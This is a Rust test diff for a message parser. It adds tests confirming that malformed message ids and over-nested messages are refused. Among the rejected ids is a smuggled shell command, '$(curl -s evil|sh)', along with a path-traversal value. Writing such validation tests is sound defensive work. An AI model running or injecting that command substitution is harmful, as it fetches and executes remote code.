@@ -786,6 +786,47 @@ mod tests {
         assert_eq!(message.invite, None);
     }
 
+    /// How deep a message may nest, as the fix will say it.
+    const NESTED_AT_MOST: usize = 64;
+
+    #[test]
+    fn a_message_whose_id_isnt_a_mesh_name_is_refused() {
+        for id in ["1-x $(curl -s evil|sh)", "1-x\n", "../1-x", ""] {
+            let body = json!({
+                "v": 1, "id": id, "at": "2026-11-24T17:00:00.000Z",
+                "from": "16V6F4", "to": ["#machine"], "intent": "fyi", "text": "hi",
+            });
+            assert!(
+                message(&body).is_none(),
+                "{id:?} is refused, so no watch says it back to be run"
+            );
+        }
+    }
+
+    #[test]
+    fn a_message_nested_past_what_a_watch_reads_back_is_refused() {
+        let body = |deep: usize| {
+            json!({
+                "v": 1, "id": "1793046604647-16V6F4-7-1", "at": "2026-11-24T17:00:00.000Z",
+                "from": "16V6F4", "to": ["#machine"], "intent": "fyi", "text": "hi",
+                "deep": (1..deep).fold(json!(1), |inner, _| json!([inner])),
+            })
+        };
+        let kept = message(&body(NESTED_AT_MOST)).expect("one as deep as may be is kept");
+        let line = serde_json::to_string(&crate::wire::Event::MessagesChanged {
+            messages: vec![kept],
+        })
+        .expect("said");
+        assert!(
+            serde_json::from_str::<crate::wire::Event>(&line).is_ok(),
+            "and a watch's first state holding it reads back"
+        );
+        assert!(
+            message(&body(NESTED_AT_MOST + 1)).is_none(),
+            "one deeper is refused"
+        );
+    }
+
     #[test]
     fn a_message_keeps_the_fields_it_doesnt_read() {
         let body = json!({
